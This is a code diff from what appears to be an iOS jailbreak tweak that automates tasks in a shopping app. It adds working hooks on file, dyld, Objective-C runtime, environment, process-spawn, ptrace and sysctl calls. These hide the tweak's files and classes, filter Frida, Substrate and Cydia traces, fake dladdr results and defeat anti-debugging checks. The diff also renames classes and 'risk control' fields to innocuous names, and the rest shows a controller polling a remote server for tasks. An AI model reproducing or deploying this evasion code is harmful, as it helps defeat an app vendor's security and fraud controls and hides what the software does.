+static int (*SHPOriginalLstat)(const char *, struct stat *) = NULL;
+static int (*SHPOriginalOpen)(const char *, int, ...) = NULL;
+static FILE *(*SHPOriginalFopen)(const char *, const char *) = NULL;
+static DIR *(*SHPOriginalOpendir)(const char *) = NULL;
+static struct dirent *(*SHPOriginalReaddir)(DIR *) = NULL;
+static void *(*SHPOriginalDlopen)(const char *, int) = NULL;
+static void *(*SHPOriginalDlsym)(void *, const char *) = NULL;
+static int (*SHPOriginalDladdr)(const void *, Dl_info *) = NULL;
+static uint32_t (*SHPOriginalDyldImageCount)(void) = NULL;
+static const char *(*SHPOriginalDyldGetImageName)(uint32_t) = NULL;
+static const struct mach_header *(*SHPOriginalDyldGetImageHeader)(uint32_t) = NULL;
+static intptr_t (*SHPOriginalDyldGetImageVMAddrSlide)(uint32_t) = NULL;
+static int (*SHPOriginalObjcGetClassList)(Class *, int) = NULL;
+static Class (*SHPOriginalNSClassFromString)(NSString *) = NULL;
+static Class (*SHPOriginalObjcGetClass)(const char *) = NULL;
+static Class (*SHPOriginalObjcLookUpClass)(const char *) = NULL;
+static Class (*SHPOriginalObjcGetRequiredClass)(const char *) = NULL;
+static const char **(*SHPOriginalObjcCopyImageNames)(unsigned int *) = NULL;
+static const char **(*SHPOriginalObjcCopyClassNamesForImage)(const char *, unsigned int *) = NULL;
+static char *(*SHPOriginalGetenv)(const char *) = NULL;
+static pid_t (*SHPOriginalFork)(void) = NULL;
+static int (*SHPOriginalSystem)(const char *) = NULL;
+static FILE *(*SHPOriginalPopen)(const char *, const char *) = NULL;
+static char *(*SHPOriginalRealpath)(const char *, char *) = NULL;
+static ssize_t (*SHPOriginalReadlink)(const char *, char *, size_t) = NULL;
+static int (*SHPOriginalPtrace)(int, pid_t, void *, int) = NULL;
+static int (*SHPOriginalSysctl)(int *, u_int, void *, size_t *, void *, size_t) = NULL;
+static int (*SHPOriginalSysctlbyname)(const char *, void *, size_t *, void *, size_t) = NULL;
+static int (*SHPOriginalPosixSpawn)(pid_t *, const char *, const posix_spawn_file_actions_t *, const posix_spawnattr_t *, char *const [], char *const []) = NULL;
+static int (*SHPOriginalPosixSpawnp)(pid_t *, const char *, const posix_spawn_file_actions_t *, const posix_spawnattr_t *, char *const [], char *const []) = NULL;
+
+static int SHPAccessHook(const char *path, int mode) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return -1;
+    }
+    return SHPOriginalAccess ? SHPOriginalAccess(path, mode) : -1;
+}
+
+static int SHPStatHook(const char *path, struct stat *buf) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return -1;
+    }
+    return SHPOriginalStat ? SHPOriginalStat(path, buf) : -1;
+}
+
+static int SHPLstatHook(const char *path, struct stat *buf) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return -1;
+    }
+    return SHPOriginalLstat ? SHPOriginalLstat(path, buf) : -1;
+}
+
+static int SHPOpenHook(const char *path, int flags, ...) {
+    mode_t mode = 0;
+    BOOL hasMode = (flags & O_CREAT) != 0;
+    if (hasMode) {
+        va_list args;
+        va_start(args, flags);
+        mode = (mode_t)va_arg(args, int);
+        va_end(args);
+    }
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return -1;
+    }
+    if (!SHPOriginalOpen) {
+        errno = ENOENT;
+        return -1;
+    }
+    return hasMode ? SHPOriginalOpen(path, flags, mode) : SHPOriginalOpen(path, flags);
+}
+
+static FILE *SHPFopenHook(const char *path, const char *mode) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return NULL;
+    }
+    return SHPOriginalFopen ? SHPOriginalFopen(path, mode) : NULL;
+}
+
+static DIR *SHPOpendirHook(const char *path) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return NULL;
+    }
+    return SHPOriginalOpendir ? SHPOriginalOpendir(path) : NULL;
+}
+
+static struct dirent *SHPReaddirHook(DIR *dirp) {
+    if (!SHPOriginalReaddir) {
+        return NULL;
+    }
+    struct dirent *entry = NULL;
+    do {
+        entry = SHPOriginalReaddir(dirp);
+    } while (entry && SHPCStringShouldHide(entry->d_name));
+    return entry;
+}
+
+static void *SHPDlopenHook(const char *path, int mode) {
+    if (SHPCStringShouldHide(path)) {
+        return NULL;
+    }
+    return SHPOriginalDlopen ? SHPOriginalDlopen(path, mode) : NULL;
+}
+
+static BOOL SHPDyldOriginalIndexIsVisible(uint32_t imageIndex) {
+    const char *name = SHPOriginalDyldGetImageName ? SHPOriginalDyldGetImageName(imageIndex) : NULL;
+    return !SHPCStringShouldHide(name);
+}
+
+static uint32_t SHPVisibleDyldImageCount(void) {
+    uint32_t originalCount = SHPOriginalDyldImageCount ? SHPOriginalDyldImageCount() : 0;
+    uint32_t visibleCount = 0;
+    for (uint32_t index = 0; index < originalCount; index++) {
+        if (SHPDyldOriginalIndexIsVisible(index)) {
+            visibleCount++;
+        }
+    }
+    return visibleCount;
+}
+
+static uint32_t SHPOriginalDyldIndexForVisibleIndex(uint32_t visibleIndex, BOOL *found) {
+    if (found) {
+        *found = NO;
+    }
+
+    uint32_t originalCount = SHPOriginalDyldImageCount ? SHPOriginalDyldImageCount() : 0;
+    uint32_t currentVisible = 0;
+    for (uint32_t originalIndex = 0; originalIndex < originalCount; originalIndex++) {
+        if (!SHPDyldOriginalIndexIsVisible(originalIndex)) {
+            continue;
+        }
+        if (currentVisible == visibleIndex) {
+            if (found) {
+                *found = YES;
+            }
+            return originalIndex;
+        }
+        currentVisible++;
+    }
+    return visibleIndex;
+}
+
+static uint32_t SHPDyldImageCountHook(void) {
+    return SHPVisibleDyldImageCount();
+}
+
+static const char *SHPDyldGetImageNameHook(uint32_t imageIndex) {
+    BOOL found = NO;
+    uint32_t originalIndex = SHPOriginalDyldIndexForVisibleIndex(imageIndex, &found);
+    if (!found) {
+        return NULL;
+    }
+    return SHPOriginalDyldGetImageName ? SHPOriginalDyldGetImageName(originalIndex) : NULL;
+}
+
+static const struct mach_header *SHPDyldGetImageHeaderHook(uint32_t imageIndex) {
+    BOOL found = NO;
+    uint32_t originalIndex = SHPOriginalDyldIndexForVisibleIndex(imageIndex, &found);
+    if (!found) {
+        return NULL;
+    }
+    return SHPOriginalDyldGetImageHeader ? SHPOriginalDyldGetImageHeader(originalIndex) : NULL;
+}
+
+static intptr_t SHPDyldGetImageVMAddrSlideHook(uint32_t imageIndex) {
+    BOOL found = NO;
+    uint32_t originalIndex = SHPOriginalDyldIndexForVisibleIndex(imageIndex, &found);
+    if (!found) {
+        return 0;
+    }
+    return SHPOriginalDyldGetImageVMAddrSlide ? SHPOriginalDyldGetImageVMAddrSlide(originalIndex) : 0;
+}
+
+static int SHPObjcGetClassListHook(Class *buffer, int bufferCount) {
+    if (!SHPOriginalObjcGetClassList) {
+        return 0;
+    }
+
+    int total = SHPOriginalObjcGetClassList(NULL, 0);
+    if (total <= 0) {
+        return total;
+    }
+
+    Class *tmp = (Class *)calloc((size_t)total, sizeof(Class));
+    if (!tmp) {
+        return SHPOriginalObjcGetClassList(buffer, bufferCount);
+    }
+    int got = SHPOriginalObjcGetClassList(tmp, total);
+    int visible = 0;
+    for (int i = 0; i < got; i++) {
+        if (!SHPClassShouldHide(tmp[i])) {
+            if (buffer && visible < bufferCount) {
+                buffer[visible] = tmp[i];
+            }
+            visible++;
+        }
+    }
+    free(tmp);
+    return visible;
+}
+
+static BOOL SHPAddressBelongsToHiddenImage(void *address) {
+    if (!address) {
+        return NO;
+    }
+
+    Dl_info info;
+    memset(&info, 0, sizeof(info));
+    int ok = SHPOriginalDladdr ? SHPOriginalDladdr(address, &info) : dladdr(address, &info);
+    if (!ok) {
+        return NO;
+    }
+
+    return SHPCStringShouldHide(info.dli_fname) || SHPCStringShouldHide(info.dli_sname);
+}
+
+static BOOL SHPExternalCallerShouldHideName(void *returnAddress, NSString *name) {
+    return SHPTextShouldHide(name) && !SHPAddressBelongsToHiddenImage(returnAddress);
+}
+
+static BOOL SHPExternalCallerShouldHideCString(void *returnAddress, const char *name) {
+    return SHPCStringShouldHide(name) && !SHPAddressBelongsToHiddenImage(returnAddress);
+}
+
+static Class SHPNSClassFromStringHook(NSString *className) {
+    if (SHPExternalCallerShouldHideName(SHP_CALLER_ADDRESS(), className)) {
+        return Nil;
+    }
+    return SHPOriginalNSClassFromString ? SHPOriginalNSClassFromString(className) : Nil;
+}
+
+static Class SHPObjcGetClassHook(const char *name) {
+    if (SHPExternalCallerShouldHideCString(SHP_CALLER_ADDRESS(), name)) {
+        return Nil;
+    }
+    return SHPOriginalObjcGetClass ? SHPOriginalObjcGetClass(name) : Nil;
+}
+
+static Class SHPObjcLookUpClassHook(const char *name) {
+    if (SHPExternalCallerShouldHideCString(SHP_CALLER_ADDRESS(), name)) {
+        return Nil;
+    }
+    return SHPOriginalObjcLookUpClass ? SHPOriginalObjcLookUpClass(name) : Nil;
+}
+
+static Class SHPObjcGetRequiredClassHook(const char *name) {
+    if (SHPExternalCallerShouldHideCString(SHP_CALLER_ADDRESS(), name)) {
+        return Nil;
+    }
+    return SHPOriginalObjcGetRequiredClass ? SHPOriginalObjcGetRequiredClass(name) : Nil;
+}
+
+static const char **SHPFilterCopiedCStringArray(const char **items, unsigned int *outCount) {
+    if (!items || !outCount || *outCount == 0) {
+        return items;
+    }
+
+    unsigned int visible = 0;
+    for (unsigned int index = 0; index < *outCount; index++) {
+        const char *item = items[index];
+        if (!SHPCStringShouldHide(item)) {
+            items[visible++] = item;
+        }
+    }
+    *outCount = visible;
+    return items;
+}
+
+static const char **SHPObjcCopyImageNamesHook(unsigned int *outCount) {
+    const char **items = SHPOriginalObjcCopyImageNames ? SHPOriginalObjcCopyImageNames(outCount) : NULL;
+    return SHPFilterCopiedCStringArray(items, outCount);
+}
+
+static const char **SHPObjcCopyClassNamesForImageHook(const char *image, unsigned int *outCount) {
+    if (SHPExternalCallerShouldHideCString(SHP_CALLER_ADDRESS(), image)) {
+        if (outCount) {
+            *outCount = 0;
+        }
+        return NULL;
+    }
+
+    const char **items = SHPOriginalObjcCopyClassNamesForImage ? SHPOriginalObjcCopyClassNamesForImage(image, outCount) : NULL;
+    return SHPFilterCopiedCStringArray(items, outCount);
+}
+
+static void *SHPDlsymHook(void *handle, const char *symbol) {
+    if (SHPCStringShouldHide(symbol)) {
+        return NULL;
+    }
+    return SHPOriginalDlsym ? SHPOriginalDlsym(handle, symbol) : NULL;
+}
+
+static int SHPDladdrHook(const void *addr, Dl_info *info) {
+    int result = SHPOriginalDladdr ? SHPOriginalDladdr(addr, info) : 0;
+    if (result && info && (SHPCStringShouldHide(info->dli_fname) || SHPCStringShouldHide(info->dli_sname))) {
+        static const char kSHPNeutralImage[] = "/System/Library/Frameworks/UIKit.framework/UIKit";
+        static const char kSHPNeutralSymbol[] = "_UIApplicationMain";
+        info->dli_fname = kSHPNeutralImage;
+        info->dli_fbase = NULL;
+        info->dli_sname = kSHPNeutralSymbol;
+        info->dli_saddr = NULL;
+    }
+    return result;
+}
+
+static char *SHPGetenvHook(const char *name) {
+    NSString *key = SHPStringFromCString(name).uppercaseString;
+    if (SHPTextShouldHide(key) ||
+        [key containsString:@"DYLD"] ||
+        [key containsString:@"SUBSTRATE"] ||
+        [key containsString:@"FRIDA"] ||
+        [key containsString:@"CYDIA"]) {
+        return NULL;
+    }
+
+    char *value = SHPOriginalGetenv ? SHPOriginalGetenv(name) : NULL;
+    if (SHPCStringShouldHide(value)) {
+        if ([key isEqualToString:@"PATH"]) {
+            static char kSHPSanitizedPath[] = "/usr/bin:/bin:/usr/sbin:/sbin";
+            return kSHPSanitizedPath;
+        }
+        return NULL;
+    }
+    return value;
+}
+
+static char *SHPRealpathHook(const char *path, char *resolvedPath) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        if (resolvedPath) {
+            resolvedPath[0] = '\0';
+        }
+        return NULL;
+    }
+
+    char *result = SHPOriginalRealpath ? SHPOriginalRealpath(path, resolvedPath) : NULL;
+    if (SHPCStringShouldHide(result)) {
+        errno = ENOENT;
+        if (resolvedPath) {
+            resolvedPath[0] = '\0';
+        }
+        return NULL;
+    }
+    return result;
+}
+
+static ssize_t SHPReadlinkHook(const char *path, char *buf, size_t bufSize) {
+    if (SHPCStringShouldHide(path)) {
+        errno = ENOENT;
+        return -1;
+    }
+
+    ssize_t result = SHPOriginalReadlink ? SHPOriginalReadlink(path, buf, bufSize) : -1;
+    if (result > 0 && buf) {
+        NSString *target = [[NSString alloc] initWithBytes:buf length:(NSUInteger)result encoding:NSUTF8StringEncoding];
+        if (SHPTextShouldHide(target)) {
+            if (bufSize > 0) {
+                memset(buf, 0, bufSize);
+            }
+            errno = ENOENT;
+            return -1;
+        }
+    }
+    return result;
+}
+
+static pid_t SHPForkHook(void) {
+    errno = EAGAIN;
+    return -1;
+}
+
+static int SHPSystemHook(const char *command) {
+    if (!command) {
+        return SHPOriginalSystem ? SHPOriginalSystem(command) : 0;
+    }
+    if (SHPCommandShouldDeny(SHPStringFromCString(command))) {
+        errno = ENOENT;
+        return 127;
+    }
+    return SHPOriginalSystem ? SHPOriginalSystem(command) : 127;
+}
+
+static FILE *SHPPopenHook(const char *command, const char *mode) {
+    if (SHPCommandShouldDeny(SHPStringFromCString(command))) {
+        errno = ENOENT;
+        return NULL;
+    }
+    return SHPOriginalPopen ? SHPOriginalPopen(command, mode) : NULL;
+}
+
+static BOOL SHPSpawnRequestShouldDeny(const char *path, char *const argv[]) {
+    if (SHPCStringShouldHide(path) || SHPCommandShouldDeny(SHPStringFromCString(path))) {
+        return YES;
+    }
+    return SHPArgvShouldDeny(argv);
+}
+
+static int SHPPosixSpawnHook(pid_t *pid, const char *path, const posix_spawn_file_actions_t *fileActions, const posix_spawnattr_t *attrp, char *const argv[], char *const envp[]) {
+    if (SHPSpawnRequestShouldDeny(path, argv)) {
+        errno = ENOENT;
+        return ENOENT;
+    }
+    return SHPOriginalPosixSpawn ? SHPOriginalPosixSpawn(pid, path, fileActions, attrp, argv, envp) : ENOENT;
+}
+
+static int SHPPosixSpawnpHook(pid_t *pid, const char *file, const posix_spawn_file_actions_t *fileActions, const posix_spawnattr_t *attrp, char *const argv[], char *const envp[]) {
+    if (SHPSpawnRequestShouldDeny(file, argv)) {
+        errno = ENOENT;
+        return ENOENT;
+    }
+    return SHPOriginalPosixSpawnp ? SHPOriginalPosixSpawnp(pid, file, fileActions, attrp, argv, envp) : ENOENT;
+}
+
+#ifndef PT_DENY_ATTACH
+#define PT_DENY_ATTACH 31
+#endif
+
+#ifndef P_TRACED
+#define P_TRACED 0x00000800
+#endif
+
+static int SHPPtraceHook(int request, pid_t pid, void *addr, int data) {
+    if (request == PT_DENY_ATTACH) {
+        return 0;
+    }
+    return SHPOriginalPtrace ? SHPOriginalPtrace(request, pid, addr, data) : 0;
+}
+
+static void SHPSanitizeKinfoProc(void *oldp, size_t *oldlenp) {
+    if (!oldp || !oldlenp || *oldlenp < sizeof(struct kinfo_proc)) {
+        return;
+    }
+    struct kinfo_proc *info = (struct kinfo_proc *)oldp;
+    info->kp_proc.p_flag &= ~P_TRACED;
+}
+
+static int SHPSysctlHook(int *name, u_int namelen, void *oldp, size_t *oldlenp, void *newp, size_t newlen) {
+    int result = SHPOriginalSysctl ? SHPOriginalSysctl(name, namelen, oldp, oldlenp, newp, newlen) : -1;
+    if (result == 0 && name && namelen >= 4 &&
+        name[0] == CTL_KERN &&
+        name[1] == KERN_PROC &&
+        name[2] == KERN_PROC_PID) {
+        SHPSanitizeKinfoProc(oldp, oldlenp);
+    }
+    return result;
+}
+
+static int SHPSysctlbynameHook(const char *name, void *oldp, size_t *oldlenp, void *newp, size_t newlen) {
+    int result = SHPOriginalSysctlbyname ? SHPOriginalSysctlbyname(name, oldp, oldlenp, newp, newlen) : -1;
+    NSString *key = SHPStringFromCString(name).lowercaseString;
+    if (result == 0 && [key containsString:@"kern.proc"]) {
+        SHPSanitizeKinfoProc(oldp, oldlenp);
+    }
+    return result;
+}
+
+static void SHPHookSymbol(const char *name, void *replacement, void **original) {
+    void *symbol = dlsym(RTLD_DEFAULT, name);
+    if (symbol) {
+        MSHookFunction(symbol, replacement, original);
+    }
+}
+
+static void SHPHookInstanceMethodIfAvailable(Class cls, SEL selector, IMP replacement, IMP *original) {
+    if (cls && selector && class_getInstanceMethod(cls, selector)) {
+        MSHookMessageEx(cls, selector, replacement, original);
+    }
+}
+
+static void SHPHookClassMethodIfAvailable(Class cls, SEL selector, IMP replacement, IMP *original) {
+    Class metaClass = cls ? object_getClass(cls) : Nil;
+    if (metaClass && selector && class_getClassMethod(cls, selector)) {
+        MSHookMessageEx(metaClass, selector, replacement, original);
+    }
+}
+
+static void SHPInstallStealthHooks(void) {
+    if (SHPStealthHooksInstalled) {
+        return;
+    }
+    SHPStealthHooksInstalled = YES;
+
+    @try {
+        Class fileManagerClass = objc_getClass("NSFileManager");
+        if (fileManagerClass) {
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(fileExistsAtPath:), (IMP)&SHPFileExistsAtPathHook, &SHPOriginalFileExistsAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(fileExistsAtPath:isDirectory:), (IMP)&SHPFileExistsAtPathIsDirectoryHook, &SHPOriginalFileExistsAtPathIsDirectoryIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(contentsOfDirectoryAtPath:error:), (IMP)&SHPContentsOfDirectoryAtPathHook, &SHPOriginalContentsOfDirectoryAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(subpathsAtPath:), (IMP)&SHPSubpathsAtPathHook, &SHPOriginalSubpathsAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(attributesOfItemAtPath:error:), (IMP)&SHPAttributesOfItemAtPathHook, &SHPOriginalAttributesOfItemAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(contentsAtPath:), (IMP)&SHPContentsAtPathHook, &SHPOriginalContentsAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(enumeratorAtPath:), (IMP)&SHPEnumeratorAtPathHook, &SHPOriginalEnumeratorAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(destinationOfSymbolicLinkAtPath:error:), (IMP)&SHPDestinationOfSymbolicLinkAtPathHook, &SHPOriginalDestinationOfSymbolicLinkAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(isReadableFileAtPath:), (IMP)&SHPIsReadableFileAtPathHook, &SHPOriginalIsReadableFileAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(isWritableFileAtPath:), (IMP)&SHPIsWritableFileAtPathHook, &SHPOriginalIsWritableFileAtPathIMP);
+            SHPHookInstanceMethodIfAvailable(fileManagerClass, @selector(isExecutableFileAtPath:), (IMP)&SHPIsExecutableFileAtPathHook, &SHPOriginalIsExecutableFileAtPathIMP);
+        }
+
+        Class bundleClass = objc_getClass("NSBundle");
+        if (bundleClass) {
+            SHPHookClassMethodIfAvailable(bundleClass, @selector(allBundles), (IMP)&SHPNSBundleAllBundlesHook, &SHPOriginalNSBundleAllBundlesIMP);
+            SHPHookClassMethodIfAvailable(bundleClass, @selector(allFrameworks), (IMP)&SHPNSBundleAllFrameworksHook, &SHPOriginalNSBundleAllFrameworksIMP);
+        }
+
+        Class applicationClass = objc_getClass("UIApplication");
+        SHPHookInstanceMethodIfAvailable(applicationClass, @selector(canOpenURL:), (IMP)&SHPCanOpenURLHook, &SHPOriginalCanOpenURLIMP);
+        SHPHookInstanceMethodIfAvailable(applicationClass, @selector(windows), (IMP)&SHPUIApplicationWindowsHook, &SHPOriginalUIApplicationWindowsIMP);
+        SHPHookInstanceMethodIfAvailable(applicationClass, @selector(keyWindow), (IMP)&SHPUIApplicationKeyWindowHook, &SHPOriginalUIApplicationKeyWindowIMP);
+
+        Class windowSceneClass = objc_getClass("UIWindowScene");
+        SHPHookInstanceMethodIfAvailable(windowSceneClass, @selector(windows), (IMP)&SHPUIWindowSceneWindowsHook, &SHPOriginalUIWindowSceneWindowsIMP);
+
+        Class processInfoClass = objc_getClass("NSProcessInfo");
+        SHPHookInstanceMethodIfAvailable(processInfoClass, @selector(environment), (IMP)&SHPProcessInfoEnvironmentHook, &SHPOriginalProcessInfoEnvironmentIMP);
+
+        Class stringClass = objc_getClass("NSString");
+        SHPHookClassMethodIfAvailable(stringClass, @selector(stringWithContentsOfFile:encoding:error:), (IMP)&SHPNSStringWithContentsEncodingHook, &SHPOriginalNSStringWithContentsEncodingIMP);
+        SHPHookClassMethodIfAvailable(stringClass, @selector(stringWithContentsOfFile:usedEncoding:error:), (IMP)&SHPNSStringWithContentsUsedEncodingHook, &SHPOriginalNSStringWithContentsUsedEncodingIMP);
+
+        Class dataClass = objc_getClass("NSData");
+        SHPHookClassMethodIfAvailable(dataClass, @selector(dataWithContentsOfFile:options:error:), (IMP)&SHPNSDataWithContentsOptionsHook, &SHPOriginalNSDataWithContentsOptionsIMP);
+        SHPHookClassMethodIfAvailable(dataClass, @selector(dataWithContentsOfFile:), (IMP)&SHPNSDataWithContentsHook, &SHPOriginalNSDataWithContentsIMP);
+
+        Class workspaceClass = NSClassFromString(@"LSApplicationWorkspace");
+        SHPHookInstanceMethodIfAvailable(workspaceClass, @selector(allInstalledApplications), (IMP)&SHPLSAllInstalledApplicationsHook, &SHPOriginalLSAllInstalledApplicationsIMP);
+        SHPHookInstanceMethodIfAvailable(workspaceClass, @selector(applicationIsInstalled:), (IMP)&SHPLSApplicationIsInstalledHook, &SHPOriginalLSApplicationIsInstalledIMP);
+        SHPHookInstanceMethodIfAvailable(workspaceClass, @selector(applicationForIdentifier:), (IMP)&SHPLSApplicationForIdentifierHook, &SHPOriginalLSApplicationForIdentifierIMP);
+        SHPHookInstanceMethodIfAvailable(workspaceClass, @selector(applicationsAvailableForOpeningURL:), (IMP)&SHPLSApplicationsAvailableForOpeningURLHook, &SHPOriginalLSApplicationsAvailableForOpeningURLIMP);
+
+        SHPHookSymbol("access", (void *)&SHPAccessHook, (void **)&SHPOriginalAccess);
+        SHPHookSymbol("stat", (void *)&SHPStatHook, (void **)&SHPOriginalStat);
+        SHPHookSymbol("lstat", (void *)&SHPLstatHook, (void **)&SHPOriginalLstat);
+        SHPHookSymbol("open", (void *)&SHPOpenHook, (void **)&SHPOriginalOpen);
+        SHPHookSymbol("fopen", (void *)&SHPFopenHook, (void **)&SHPOriginalFopen);
+        SHPHookSymbol("opendir", (void *)&SHPOpendirHook, (void **)&SHPOriginalOpendir);
+        SHPHookSymbol("readdir", (void *)&SHPReaddirHook, (void **)&SHPOriginalReaddir);
+        SHPHookSymbol("dlopen", (void *)&SHPDlopenHook, (void **)&SHPOriginalDlopen);
+        SHPHookSymbol("dladdr", (void *)&SHPDladdrHook, (void **)&SHPOriginalDladdr);
+        SHPHookSymbol("_dyld_image_count", (void *)&SHPDyldImageCountHook, (void **)&SHPOriginalDyldImageCount);
+        SHPHookSymbol("_dyld_get_image_name", (void *)&SHPDyldGetImageNameHook, (void **)&SHPOriginalDyldGetImageName);
+        SHPHookSymbol("_dyld_get_image_header", (void *)&SHPDyldGetImageHeaderHook, (void **)&SHPOriginalDyldGetImageHeader);
+        SHPHookSymbol("_dyld_get_image_vmaddr_slide", (void *)&SHPDyldGetImageVMAddrSlideHook, (void **)&SHPOriginalDyldGetImageVMAddrSlide);
+        SHPHookSymbol("objc_getClassList", (void *)&SHPObjcGetClassListHook, (void **)&SHPOriginalObjcGetClassList);
+        SHPHookSymbol("NSClassFromString", (void *)&SHPNSClassFromStringHook, (void **)&SHPOriginalNSClassFromString);
+        SHPHookSymbol("objc_getClass", (void *)&SHPObjcGetClassHook, (void **)&SHPOriginalObjcGetClass);
+        SHPHookSymbol("objc_lookUpClass", (void *)&SHPObjcLookUpClassHook, (void **)&SHPOriginalObjcLookUpClass);
+        SHPHookSymbol("objc_getRequiredClass", (void *)&SHPObjcGetRequiredClassHook, (void **)&SHPOriginalObjcGetRequiredClass);
+        SHPHookSymbol("objc_copyImageNames", (void *)&SHPObjcCopyImageNamesHook, (void **)&SHPOriginalObjcCopyImageNames);
+        SHPHookSymbol("objc_copyClassNamesForImage", (void *)&SHPObjcCopyClassNamesForImageHook, (void **)&SHPOriginalObjcCopyClassNamesForImage);
+        SHPHookSymbol("getenv", (void *)&SHPGetenvHook, (void **)&SHPOriginalGetenv);
+        SHPHookSymbol("realpath", (void *)&SHPRealpathHook, (void **)&SHPOriginalRealpath);
+        SHPHookSymbol("readlink", (void *)&SHPReadlinkHook, (void **)&SHPOriginalReadlink);
+        SHPHookSymbol("fork", (void *)&SHPForkHook, (void **)&SHPOriginalFork);
+        SHPHookSymbol("system", (void *)&SHPSystemHook, (void **)&SHPOriginalSystem);
+        SHPHookSymbol("popen", (void *)&SHPPopenHook, (void **)&SHPOriginalPopen);
+        SHPHookSymbol("posix_spawn", (void *)&SHPPosixSpawnHook, (void **)&SHPOriginalPosixSpawn);
+        SHPHookSymbol("posix_spawnp", (void *)&SHPPosixSpawnpHook, (void **)&SHPOriginalPosixSpawnp);
+        SHPHookSymbol("ptrace", (void *)&SHPPtraceHook, (void **)&SHPOriginalPtrace);
+        SHPHookSymbol("sysctl", (void *)&SHPSysctlHook, (void **)&SHPOriginalSysctl);
+        SHPHookSymbol("sysctlbyname", (void *)&SHPSysctlbynameHook, (void **)&SHPOriginalSysctlbyname);
+        SHPHookSymbol("dlsym", (void *)&SHPDlsymHook, (void **)&SHPOriginalDlsym);
+    } @catch (__unused NSException *exception) {}
+}
+
+@interface BTEventPassthroughWindow : UIWindow
 @end
 
-@implementation SHPPassthroughWindow
+@implementation BTEventPassthroughWindow
 
 - (UIView *)hitTest:(CGPoint)point withEvent:(UIEvent *)event {
     UIView *hitView = [super hitTest:point withEvent:event];
@@ -634,13 +1830,13 @@ static NSData *SHPGzipData(NSData *data) {
 
 @end
 
-@interface SHPFallbackNavigationPath : NSObject
+@interface BTNavigationPathProxy : NSObject
 @property (nonatomic, copy) NSString *appRL;
 + (instancetype)pathWithAppRL:(NSString *)appRL;
 - (instancetype)initWithAppRL:(NSString *)appRL;
 @end
 
-@implementation SHPFallbackNavigationPath
+@implementation BTNavigationPathProxy
 
 + (instancetype)pathWithAppRL:(NSString *)appRL {
     return [[self alloc] initWithAppRL:appRL];
@@ -676,7 +1872,7 @@ static NSData *SHPGzipData(NSData *data) {
 
 @end
 
-@interface SHPTask : NSObject
+@interface BTTaskEnvelope : NSObject
 @property (nonatomic, copy) NSString *traceID;
 @property (nonatomic, copy) NSString *itemID;
 @property (nonatomic, copy) NSString *shopID;
@@ -687,7 +1883,7 @@ static NSData *SHPGzipData(NSData *data) {
 + (instancetype)taskFromDictionary:(NSDictionary *)dictionary;
 @end
 
-@implementation SHPTask
+@implementation BTTaskEnvelope
 
 - (NSDictionary *)dictionaryRepresentation {
     NSMutableDictionary *dict = [NSMutableDictionary dictionary];
@@ -714,7 +1910,7 @@ static NSData *SHPGzipData(NSData *data) {
         return nil;
     }
 
-    SHPTask *task = [SHPTask new];
+    BTTaskEnvelope *task = [BTTaskEnvelope new];
     task.traceID = SHPStringValue(dictionary[@"traceID"]);
     task.itemID = SHPStringValue(dictionary[@"itemID"]);
     task.shopID = SHPStringValue(dictionary[@"shopID"]);
@@ -725,8 +1921,8 @@ static NSData *SHPGzipData(NSData *data) {
 
 @end
 
-@interface SHPPluginController : NSObject <UITextFieldDelegate>
-@property (nonatomic, strong) SHPPassthroughWindow *overlayWindow;
+@interface BTEventCoordinator : NSObject <UITextFieldDelegate>
+@property (nonatomic, strong) BTEventPassthroughWindow *overlayWindow;
 @property (nonatomic, strong) UIView *panelView;
 @property (nonatomic, strong) UIView *headerView;
 @property (nonatomic, strong) UIButton *collapseButton;
@@ -753,7 +1949,7 @@ static NSData *SHPGzipData(NSData *data) {
 @property (nonatomic, strong) NSURLSession *session;
 @property (nonatomic, strong) NSTimer *pollTimer;
 @property (nonatomic, strong) NSTimer *heartbeatTimer;
-@property (nonatomic, strong) SHPTask *currentTask;
+@property (nonatomic, strong) BTTaskEnvelope *currentTask;
 @property (nonatomic, copy) NSString *token;
 @property (nonatomic, copy) NSString *groupID;
 @property (nonatomic, copy) NSString *deviceID;
@@ -770,8 +1966,8 @@ static NSData *SHPGzipData(NSData *data) {
 @property (nonatomic, assign) BOOL isRestModeEnabled;
 @property (nonatomic, assign) BOOL isResting;
 @property (nonatomic, assign) NSInteger lastRestSuccessCount;
-@property (nonatomic, strong) UILabel *riskControlLabel;
-@property (nonatomic, assign) BOOL isRiskControlled;
+@property (nonatomic, strong) UILabel *pauseStateLabel;
+@property (nonatomic, assign) BOOL isPausedBySignal;
 @property (nonatomic, assign) NSInteger consecutivePDPFailures;
 @property (nonatomic, assign) NSInteger apiType;
 @property (nonatomic, assign) CGPoint panelOrigin;
@@ -780,24 +1976,29 @@ static NSData *SHPGzipData(NSData *data) {
 @property (nonatomic, assign) CGSize panelSize;
 + (instancetype)shared;
 - (void)start;
-- (void)installCaptureHooksIfNeeded;
-- (void)installShopeeSpecificHooksIfNeeded;
+- (void)installBaseCaptureIfNeeded;
+- (void)installExtendedCaptureIfNeeded;
+- (NSArray<NSString *> *)controlURLCandidates;
+- (void)sendControlJSONRequestWithMethod:(NSString *)method
+                                    body:(NSDictionary *)body
+                              authorized:(BOOL)authorized
+                              completion:(void (^)(NSInteger statusCode, id jsonObject, NSData *data, NSError *error))completion;
 - (void)scheduleNextTaskCycleWithReason:(NSString *)reason immediate:(BOOL)immediate;
